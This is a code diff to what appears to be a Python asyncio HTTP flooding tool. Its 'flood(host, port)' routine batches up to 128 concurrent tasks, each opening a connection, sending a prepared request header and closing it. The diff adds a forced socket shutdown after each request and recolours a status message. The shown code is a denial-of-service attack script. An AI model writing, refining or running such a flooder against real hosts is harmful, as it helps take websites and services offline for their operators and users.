@@ -46,6 +46,8 @@ class HTTP :
 		self.request_header = await self.prepare()
 		writer.write(self.request_header.encode())
 		await writer.drain()
+		sock = writer.transport.get_extra_info("socket")
+		sock.shutdown(SHUT_RDWR)
 		writer.close()
 		return
 
@@ -57,7 +59,7 @@ async def flood(host : str, port : int) -> None :
 		if (len(buffer) >= 128) :
 			print("\x1b[31m[!] BUFFER is full, gathering...\x1b[0m")
 			await asyncio.gather(*buffer, return_exceptions = True)
-			print("\x1b[31m[+] gathered\x1b[0m")
+			print("\x1b[32m[+] gathered\x1b[0m")
 		task = loop.create_task(req.request())
 		buffer.add(task)
 		task.add_done_callback(buffer.discard)
